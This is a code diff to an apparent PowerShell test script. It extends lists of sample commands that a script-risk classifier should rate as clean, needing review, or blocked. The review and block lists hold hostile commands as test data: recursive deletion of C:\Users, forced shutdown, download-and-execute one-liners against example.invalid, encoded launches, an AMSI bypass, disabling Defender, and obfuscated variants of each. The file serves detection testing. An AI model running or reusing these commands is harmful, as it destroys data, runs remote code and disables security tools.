@@ -5,19 +5,41 @@ $clean = @(
     'Get-ChildItem | Where-Object Length -gt 10 | Sort-Object Length | Select-Object -First 5 | Format-Table',
     'function Get-Total { param($a) ($a | Measure-Object -Sum).Sum }; Get-Total @(1,2,3)',
     '$l = New-Object System.Collections.ArrayList; [void]$l.Add(1); [math]::Round(1.234, 1); [datetime]::Now.ToString("yyyy")',
-    'Get-Process | ForEach-Object { $_.Name.ToUpper() } | Out-Null; $x = 1 2>$null'
+    'Get-Process | ForEach-Object { $_.Name.ToUpper() } | Out-Null; $x = 1 2>$null',
+    '1..3 | ForEach-Object -Begin { $s = 0 } -Process { $s += $_ } -End { $s }',
+    '$l = New-Object -TypeName System.Collections.ArrayList'
 )
 $review = @(
     'Remove-Item C:\Users -Recurse -Force', 'if ($env:OS -eq "Windows_NT") { Set-Content C:\a.txt x }', 'gci C:\ | % Delete',
     '(Get-Item C:\a.txt).Delete()', '[System.IO.File]::Delete("C:\a.txt")', '$m = "Del" + "ete"; (Get-Item a).$m()', '"x" > C:\a.txt',
     '${C:\a.txt} = "x"', '& ("Rem" + "ove-Item") C:\a', 'cmd.exe /c del C:\a', 'Import-Module .\other.psm1', '. .\other.ps1', 'using module .\x.psm1',
     'Get-CimInstance Win32_Process', '[Diagnostics.Process]::Start("calc")', 'New-Object System.Net.WebClient', 'Stop-Service Spooler',
-    'function Get-X { Remove-Item C:\ }; Get-X', '$ExecutionContext.InvokeCommand.InvokeScript("x")', 'Get-Content a | Set-Content b'
+    'function Get-X { Remove-Item C:\ }; Get-X', '$ExecutionContext.InvokeCommand.InvokeScript("x")', 'Get-Content a | Set-Content b',
+    'if ($false) { function Remove-Item { } }; if ($env:OS -eq "Windows_NT") { Remove-Item C:\Users -Recurse -Force }',
+    'if ($false) { function Stop-Computer { } }; if ($env:OS -eq "Windows_NT") { Stop-Computer -Force }',
+    'Stop-Computer -Force; function Stop-Computer { }',
+    'New-Object -ArgumentList "System.String" -TypeName System.Diagnostics.Process',
+    'New-Object -TypeName:System.Net.WebClient "System.String"',
+    'New-Object -ArgumentList "System.String" -ComObject WScript.Shell',
+    '$m = "Delete"; Get-ChildItem | ForEach-Object $m',
+    'Get-ChildItem | % ("Del" + "ete")',
+    'Get-ChildItem | % -MemberName:Delete',
+    './Get-ChildItem',
+    "#Requires -Modules ActiveDirectory`nWrite-Output hi"
 )
 $block = @(
     'iex (iwr http://example.invalid/a.ps1)', 'IEX (New-Object Net.WebClient).DownloadString("http://example.invalid")', 'powershell -nop -enc SQBFAFgA',
     'Set-MpPreference -DisableRealtimeMonitoring $true', '[Ref].Assembly.GetType("System.Management.Automation.AmsiUtils")', 'if (',
-    'iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("eA==")))', '[Reflection.Assembly]::Load($bytes)', 'rundll32.exe a.dll,b'
+    'iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String("eA==")))', '[Reflection.Assembly]::Load($bytes)', 'rundll32.exe a.dll,b',
+    'Microsoft.PowerShell.Utility\iex (iwr http://example.invalid/a.ps1)',
+    'C:/Windows/System32/powershell.exe -enc SQBFAFgA',
+    'powershell -e:SQBFAFgA',
+    'powershell /ec SQBFAFgA',
+    "pwsh $([char]0x2013)enc SQBFAFgA",
+    'C:/Windows/System32/certutil.exe -decode a b',
+    'installutil.exe /logfile= payload.dll',
+    '$ExecutionContext.InvokeCommand.InvokeScript((iwr http://example.invalid/a.ps1))',
+    "using namespace System.Reflection`n[Assembly]::Load(`$bytes)"
 )
 $rank = @{ info = 0; low = 1; medium = 2; high = 3 }
 $failed = 0
